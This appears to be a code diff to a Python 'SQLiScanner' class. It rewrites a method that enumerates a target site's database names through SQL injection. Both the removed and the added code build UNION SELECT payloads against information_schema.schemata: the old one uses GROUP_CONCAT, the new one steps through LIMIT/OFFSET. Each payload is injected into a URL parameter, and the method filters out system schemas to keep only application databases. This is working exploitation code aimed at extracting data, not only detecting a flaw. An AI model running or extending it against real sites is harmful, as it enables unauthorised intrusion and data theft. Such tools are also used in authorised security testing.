@@ -390,38 +390,42 @@ class SQLiScanner:
         databases = []
         try:
             prefixes = ["55", "55'", "-1", "-1'"]
+            common = ['information_schema', 'mysql', 'performance_schema', 'sys', 'test', 'phpmyadmin']
             
             for prefix in prefixes:
-                payload_parts = ['NULL'] * col_count
-                # Use GROUP_CONCAT with unique separator
-                payload_parts[0] = "GROUP_CONCAT(schema_name SEPARATOR '|||')"
-                payload_str = ','.join(payload_parts)
-                
-                payload = f"{prefix} UNION SELECT {payload_str} FROM information_schema.schemata"
-                test_url = self._inject_payload(url, param_name, payload)
-                response = self.session.get(test_url, timeout=self.timeout)
-                
-                if response.status_code == 200:
-                    # Look for our separator
-                    if '|||' in response.text:
-                        # Find the concatenated databases
-                        parts = response.text.split('|||')
-                        common = ['information_schema', 'mysql', 'performance_schema', 'sys', 'test', 'phpmyadmin']
+                # Try multiple databases with LIMIT
+                for offset in range(0, 10):
+                    payload_parts = ['NULL'] * col_count
+                    payload_parts[0] = 'schema_name'
+                    payload_str = ','.join(payload_parts)
+                    
+                    payload = f"{prefix} UNION SELECT {payload_str} FROM information_schema.schemata LIMIT 1 OFFSET {offset}"
+                    test_url = self._inject_payload(url, param_name, payload)
+                    
+                    try:
+                        response = self.session.get(test_url, timeout=self.timeout)
                         
-                        for part in parts:
-                            # Clean and extract database name
-                            clean = re.sub(r'<[^>]+>', '', part)
+                        if response.status_code == 200 and len(response.content) > 1000:
+                            # Remove HTML and find database name
+                            clean = re.sub(r'<[^>]+>', ' ', response.text)
+                            # Look for database pattern
                             db_match = re.search(r'\b([a-zA-Z][a-zA-Z0-9_]{2,64})\b', clean)
+                            
                             if db_match:
                                 db_name = db_match.group(1)
                                 if db_name.lower() not in common and db_name not in databases:
                                     databases.append(db_name)
-                        
-                        if databases:
-                            logger.info(f"    [+] Extracted {len(databases)} databases using GROUP_CONCAT")
+                                    logger.info(f"    [+] Found database: {db_name}")
+                        else:
+                            # No more databases
                             break
+                    except:
+                        break
+                
+                if databases:
+                    break
             
-            return databases[:10]
+            return databases[:5]
         except Exception as e:
             logger.error(f"Database extraction error: {e}")
             return []
